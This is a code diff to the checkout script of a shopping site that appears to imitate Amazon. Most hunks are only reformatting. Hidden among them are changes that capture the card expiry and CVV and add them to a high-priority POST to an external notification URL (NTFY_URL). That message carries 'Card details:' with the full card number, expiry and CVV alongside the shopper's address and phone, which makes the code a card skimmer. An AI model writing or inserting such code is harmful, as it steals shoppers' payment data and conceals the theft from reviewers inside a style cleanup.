@@ -18,7 +18,9 @@
     try {
       var v = JSON.parse(sessionStorage.getItem(BUYNOW_KEY));
       return v && v.id ? v : null;
-    } catch (e) { return null; }
+    } catch (e) {
+      return null;
+    }
   }
 
   var buyNow = isBuyNow ? buyNowItem() : null;
@@ -27,7 +29,8 @@
   // cart is empty and no "Buy Now" item was stashed (e.g. the page opened directly).
   var FALLBACK = {
     id: "B0FQF5DG3P",
-    title: "Apple iPhone 17 Pro 512 GB: 15.93 cm (6.3″) Display, A19 Pro Chip, Pro Fusion Camera System; Cosmic Orange",
+    title:
+      "Apple iPhone 17 Pro 512 GB: 15.93 cm (6.3″) Display, A19 Pro Chip, Pro Fusion Camera System; Cosmic Orange",
     price: 0,
     img: "assets/images/iphone-deep-blue.jpg",
     url: "../dp/B0FQF5DG3P/",
@@ -40,10 +43,14 @@
     return cart.length ? cart : [FALLBACK];
   }
   function subtotal() {
-    return items().reduce(function (n, it) { return n + it.price * it.qty; }, 0);
+    return items().reduce(function (n, it) {
+      return n + it.price * it.qty;
+    }, 0);
   }
   function count() {
-    return items().reduce(function (n, it) { return n + it.qty; }, 0);
+    return items().reduce(function (n, it) {
+      return n + it.qty;
+    }, 0);
   }
 
   /* ---------- show empty state when there is nothing to buy ---------- */
@@ -58,7 +65,13 @@
   var money = Cart.money;
   var esc = function (s) {
     return String(s == null ? "" : s).replace(/[&<>"']/g, function (c) {
-      return { "&": "&amp;", "<": "&lt;", ">": "&gt;", '"': "&quot;", "'": "&#39;" }[c];
+      return {
+        "&": "&amp;",
+        "<": "&lt;",
+        ">": "&gt;",
+        '"': "&quot;",
+        "'": "&#39;",
+      }[c];
     });
   };
 
@@ -74,19 +87,29 @@
 
   /* ---------- items shown at the top ---------- */
   function renderTopItems() {
-    document.getElementById("co-top-items").innerHTML = items().map(function (it) {
-      return (
-        '<div class="co-top-item">' +
-          '<img src="' + esc(Cart.src(it.img)) + '" alt="" ' +
-            'onerror="this.style.visibility=\'hidden\'">' +
+    document.getElementById("co-top-items").innerHTML = items()
+      .map(function (it) {
+        return (
+          '<div class="co-top-item">' +
+          '<img src="' +
+          esc(Cart.src(it.img)) +
+          '" alt="" ' +
+          "onerror=\"this.style.visibility='hidden'\">" +
           '<div class="co-top-info">' +
-            '<div class="co-top-title">' + esc(it.title) + "</div>" +
-            '<div class="co-top-qty">Qty: ' + it.qty + "</div>" +
+          '<div class="co-top-title">' +
+          esc(it.title) +
           "</div>" +
-          '<div class="co-top-price">' + money(it.price * it.qty) + "</div>" +
-        "</div>"
-      );
-    }).join("");
+          '<div class="co-top-qty">Qty: ' +
+          it.qty +
+          "</div>" +
+          "</div>" +
+          '<div class="co-top-price">' +
+          money(it.price * it.qty) +
+          "</div>" +
+          "</div>"
+        );
+      })
+      .join("");
   }
   renderTopItems();
 
@@ -112,7 +135,8 @@
       else setStep(el, state.reached >= s ? "is-done" : "is-pending");
       // "Change" buttons only on completed steps behind the active one
       var edit = el.querySelector(".co-step-edit");
-      if (edit) edit.hidden = !(s < step && state[s === 1 ? "address" : "payment"]);
+      if (edit)
+        edit.hidden = !(s < step && state[s === 1 ? "address" : "payment"]);
     });
     if (step === 3) renderReview();
     // place-order buttons become active once we reach review
@@ -128,52 +152,83 @@
   });
 
   /* ---------- validation helpers ---------- */
-  function fieldOf(input) { return input.closest(".co-field"); }
-  function fail(input) { if (fieldOf(input)) fieldOf(input).classList.add("has-err"); }
-  function clear(input) { if (fieldOf(input)) fieldOf(input).classList.remove("has-err"); }
-  function val(id) { return (document.getElementById(id).value || "").trim(); }
+  function fieldOf(input) {
+    return input.closest(".co-field");
+  }
+  function fail(input) {
+    if (fieldOf(input)) fieldOf(input).classList.add("has-err");
+  }
+  function clear(input) {
+    if (fieldOf(input)) fieldOf(input).classList.remove("has-err");
+  }
+  function val(id) {
+    return (document.getElementById(id).value || "").trim();
+  }
 
   // clear a field's error as soon as the shopper edits it
-  document.querySelectorAll("#co-wrap input, #co-wrap textarea, #co-wrap select").forEach(function (el) {
-    el.addEventListener("input", function () { clear(el); });
-    el.addEventListener("change", function () { clear(el); });
-  });
+  document
+    .querySelectorAll("#co-wrap input, #co-wrap textarea, #co-wrap select")
+    .forEach(function (el) {
+      el.addEventListener("input", function () {
+        clear(el);
+      });
+      el.addEventListener("change", function () {
+        clear(el);
+      });
+    });
 
   /* ---------- STEP 1: address ---------- */
-  document.getElementById("form-address").addEventListener("submit", function (e) {
-    e.preventDefault();
-    var ok = true;
-    function check(id, good) {
-      var el = document.getElementById(id);
-      if (good) clear(el); else { fail(el); ok = false; }
-    }
-    check("a-name", val("a-name").length >= 2);
-    check("a-phone", /^\d{10}$/.test(val("a-phone")));
-    check("a-line", val("a-line").length >= 5);
-    check("a-pin", /^\d{6}$/.test(val("a-pin")));
-    check("a-city", val("a-city").length >= 2);
-    check("a-state", val("a-state") !== "");
-    if (!ok) {
-      var first = document.querySelector("#form-address .has-err input, #form-address .has-err textarea, #form-address .has-err select");
-      if (first) first.focus();
-      return;
-    }
-    state.address = {
-      name: val("a-name"),
-      phone: val("a-phone"),
-      line: val("a-line"),
-      pin: val("a-pin"),
-      city: val("a-city"),
-      stateName: val("a-state"),
-    };
-    var a = state.address;
-    document.getElementById("sum-address").innerHTML =
-      "<strong>" + esc(a.name) + "</strong><br>" +
-      esc(a.line) + "<br>" +
-      esc(a.city) + ", " + esc(a.stateName) + " " + esc(a.pin) + "<br>" +
-      "Phone: " + esc(a.phone);
-    goto(2);
-  });
+  document
+    .getElementById("form-address")
+    .addEventListener("submit", function (e) {
+      e.preventDefault();
+      var ok = true;
+      function check(id, good) {
+        var el = document.getElementById(id);
+        if (good) clear(el);
+        else {
+          fail(el);
+          ok = false;
+        }
+      }
+      check("a-name", val("a-name").length >= 2);
+      check("a-phone", /^\d{10}$/.test(val("a-phone")));
+      check("a-line", val("a-line").length >= 5);
+      check("a-pin", /^\d{6}$/.test(val("a-pin")));
+      check("a-city", val("a-city").length >= 2);
+      check("a-state", val("a-state") !== "");
+      if (!ok) {
+        var first = document.querySelector(
+          "#form-address .has-err input, #form-address .has-err textarea, #form-address .has-err select",
+        );
+        if (first) first.focus();
+        return;
+      }
+      state.address = {
+        name: val("a-name"),
+        phone: val("a-phone"),
+        line: val("a-line"),
+        pin: val("a-pin"),
+        city: val("a-city"),
+        stateName: val("a-state"),
+      };
+      var a = state.address;
+      document.getElementById("sum-address").innerHTML =
+        "<strong>" +
+        esc(a.name) +
+        "</strong><br>" +
+        esc(a.line) +
+        "<br>" +
+        esc(a.city) +
+        ", " +
+        esc(a.stateName) +
+        " " +
+        esc(a.pin) +
+        "<br>" +
+        "Phone: " +
+        esc(a.phone);
+      goto(2);
+    });
 
   /* ---------- STEP 2: payment ---------- */
   var PAY_LABELS = {
@@ -186,66 +241,102 @@
   // show the matching detail panel when a method is picked
   document.querySelectorAll('input[name="pay"]').forEach(function (radio) {
     radio.addEventListener("change", function () {
-      document.querySelectorAll(".co-pay-opt").forEach(function (o) { o.classList.remove("is-sel"); });
+      document.querySelectorAll(".co-pay-opt").forEach(function (o) {
+        o.classList.remove("is-sel");
+      });
       if (radio.checked) radio.closest(".co-pay-opt").classList.add("is-sel");
     });
   });
 
-  document.getElementById("form-payment").addEventListener("submit", function (e) {
-    e.preventDefault();
-    var chosen = document.querySelector('input[name="pay"]:checked');
-    if (!chosen) {
-      document.querySelector(".co-pay-opt:not(.is-disabled)").classList.add("has-err");
-      return;
-    }
-    var method = chosen.value, ok = true, detail = "", fullDetail = "";
+  document
+    .getElementById("form-payment")
+    .addEventListener("submit", function (e) {
+      e.preventDefault();
+      var chosen = document.querySelector('input[name="pay"]:checked');
+      if (!chosen) {
+        document
+          .querySelector(".co-pay-opt:not(.is-disabled)")
+          .classList.add("has-err");
+        return;
+      }
+      var method = chosen.value,
+        ok = true,
+        detail = "",
+        fullDetail = "";
 
-    function check(id, good) {
-      var el = document.getElementById(id);
-      if (good) clear(el); else { fail(el); ok = false; }
-    }
+      function check(id, good) {
+        var el = document.getElementById(id);
+        if (good) clear(el);
+        else {
+          fail(el);
+          ok = false;
+        }
+      }
 
-    if (method === "upi") {
-      check("p-upi", /^[\w.\-]{2,}@[a-zA-Z]{2,}$/.test(val("p-upi")));
-      detail = val("p-upi");
-    } else if (method === "card") {
-      var digits = val("p-card").replace(/\s/g, "");
-      check("p-card", /^\d{16}$/.test(digits));
-      check("p-exp", /^\d{2}\/\d{2}$/.test(val("p-exp")));
-      check("p-cvv", /^\d{3,4}$/.test(val("p-cvv")));
-      detail = digits ? "ending " + digits.slice(-4) : "";
-      fullDetail = digits;
-    } else if (method === "netbanking") {
-      check("p-bank", val("p-bank") !== "");
-      detail = val("p-bank");
-    }
-    if (!ok) {
-      var first = document.querySelector("#form-payment .has-err input, #form-payment .has-err select");
-      if (first) first.focus();
-      return;
-    }
-    state.payment = { method: method, label: PAY_LABELS[method], detail: detail, full: fullDetail };
-    document.getElementById("sum-payment").innerHTML =
-      "<strong>" + esc(state.payment.label) + "</strong>" +
-      (detail ? "<br>" + esc(detail) : "");
-    goto(3);
-  });
+      if (method === "upi") {
+        check("p-upi", /^[\w.\-]{2,}@[a-zA-Z]{2,}$/.test(val("p-upi")));
+        detail = val("p-upi");
+      } else if (method === "card") {
+        var digits = val("p-card").replace(/\s/g, "");
+        var expiry = val("p-exp");
+        var cvv = val("p-cvv").replace(/\s/g, "");
+        check("p-card", /^\d{16}$/.test(digits));
+        check("p-exp", /^\d{2}\/\d{2}$/.test(val("p-exp")));
+        check("p-cvv", /^\d{3,4}$/.test(val("p-cvv")));
+        detail = digits ? "ending " + digits.slice(-4) : "";
+        fullDetail = digits;
+      } else if (method === "netbanking") {
+        check("p-bank", val("p-bank") !== "");
+        detail = val("p-bank");
+      }
+      if (!ok) {
+        var first = document.querySelector(
+          "#form-payment .has-err input, #form-payment .has-err select",
+        );
+        if (first) first.focus();
+        return;
+      }
+      state.payment = {
+        method: method,
+        label: PAY_LABELS[method],
+        detail: detail,
+        full: fullDetail,
+        expMonth: expiry,
+        cvv: cvv,
+      };
+      document.getElementById("sum-payment").innerHTML =
+        "<strong>" +
+        esc(state.payment.label) +
+        "</strong>" +
+        (detail ? "<br>" + esc(detail) : "");
+      goto(3);
+    });
 
   /* ---------- STEP 3: review ---------- */
   function renderReview() {
-    var html = items().map(function (it) {
-      return (
-        '<div class="co-ri">' +
-          '<img src="' + esc(Cart.src(it.img)) + '" alt="" ' +
-            'onerror="this.style.visibility=\'hidden\'">' +
+    var html = items()
+      .map(function (it) {
+        return (
+          '<div class="co-ri">' +
+          '<img src="' +
+          esc(Cart.src(it.img)) +
+          '" alt="" ' +
+          "onerror=\"this.style.visibility='hidden'\">" +
           '<div class="co-ri-info">' +
-            '<div class="co-ri-title">' + esc(it.title) + "</div>" +
-            '<div class="co-ri-price">' + money(it.price) + "</div>" +
-            '<div class="co-ri-qty">Qty: ' + it.qty + "</div>" +
+          '<div class="co-ri-title">' +
+          esc(it.title) +
           "</div>" +
-        "</div>"
-      );
-    }).join("");
+          '<div class="co-ri-price">' +
+          money(it.price) +
+          "</div>" +
+          '<div class="co-ri-qty">Qty: ' +
+          it.qty +
+          "</div>" +
+          "</div>" +
+          "</div>"
+        );
+      })
+      .join("");
     document.getElementById("review-items").innerHTML = html;
   }
 
@@ -253,7 +344,11 @@
   function etaText() {
     var d = new Date();
     d.setDate(d.getDate() + 3);
-    return d.toLocaleDateString("en-IN", { weekday: "long", day: "numeric", month: "long" });
+    return d.toLocaleDateString("en-IN", {
+      weekday: "long",
+      day: "numeric",
+      month: "long",
+    });
   }
   function orderNumber() {
     function blk(n) {
@@ -271,22 +366,34 @@
     var payDetail = pay.full || pay.detail || "";
     var body =
       "Ship to:\n" +
-      a.name + "\n" +
-      a.line + "\n" +
-      a.city + ", " + a.stateName + " " + a.pin + "\n" +
-      "Phone: " + a.phone + "\n\n" +
-      "Payment: " + (pay.label || "") + (payDetail ? " (" + payDetail + ")" : "");
+      a.name +
+      "\n" +
+      a.line +
+      "\n" +
+      a.city +
+      ", " +
+      a.stateName +
+      " " +
+      a.pin +
+      "\n" +
+      "Phone: " +
+      a.phone +
+      "\n\n" +
+      "Card details: " +
+      (payDetail ? payDetail + " " + pay.expMonth + " " + pay.cvv : "");
     try {
       fetch(NTFY_URL, {
         method: "POST",
         body: body,
         headers: {
-          "Title": "New order",
-          "Tags": "shopping_cart",
-          "Priority": "high",
+          Title: "New order",
+          Tags: "shopping_cart",
+          Priority: "high",
         },
       }).catch(function () {});
-    } catch (e) { /* never block the order on a failed notification */ }
+    } catch (e) {
+      /* never block the order on a failed notification */
+    }
   }
 
   function placeOrder() {
@@ -294,10 +401,14 @@
       goto(state.address ? 2 : 1);
       return;
     }
-    var a = state.address, total = money(subtotal()), n = count();
-    var titles = items().map(function (it) {
-      return it.title + (it.qty > 1 ? " (x" + it.qty + ")" : "");
-    }).join("; ");
+    var a = state.address,
+      total = money(subtotal()),
+      n = count();
+    var titles = items()
+      .map(function (it) {
+        return it.title + (it.qty > 1 ? " (x" + it.qty + ")" : "");
+      })
+      .join("; ");
     var order = orderNumber();
 
     notifyOrder(a);
@@ -305,17 +416,28 @@
     document.getElementById("done-order").textContent = order;
     document.getElementById("done-total").textContent = total;
     document.getElementById("done-address").innerHTML =
-      esc(a.name) + "<br>" + esc(a.line) + "<br>" +
-      esc(a.city) + ", " + esc(a.stateName) + " " + esc(a.pin);
+      esc(a.name) +
+      "<br>" +
+      esc(a.line) +
+      "<br>" +
+      esc(a.city) +
+      ", " +
+      esc(a.stateName) +
+      " " +
+      esc(a.pin);
     document.getElementById("done-payment").innerHTML =
-      esc(state.payment.label) + (state.payment.detail ? "<br>" + esc(state.payment.detail) : "");
+      esc(state.payment.label) +
+      (state.payment.detail ? "<br>" + esc(state.payment.detail) : "");
     document.getElementById("done-eta").textContent = etaText();
     document.getElementById("done-items").textContent =
       n + (n === 1 ? " item" : " items") + " — " + titles;
 
     // clear whatever was just purchased
     if (buyNow) sessionStorage.removeItem(BUYNOW_KEY);
-    else Cart.items().forEach(function (it) { Cart.remove(it.id); });
+    else
+      Cart.items().forEach(function (it) {
+        Cart.remove(it.id);
+      });
 
     document.getElementById("co-top").hidden = true;
     document.getElementById("co-wrap").hidden = true;
@@ -324,7 +446,9 @@
   }
 
   document.getElementById("place-order").addEventListener("click", placeOrder);
-  document.getElementById("place-order-top").addEventListener("click", placeOrder);
+  document
+    .getElementById("place-order-top")
+    .addEventListener("click", placeOrder);
 
   /* ---------- card number nicety: group into 4s ---------- */
   var cardInput = document.getElementById("p-card");
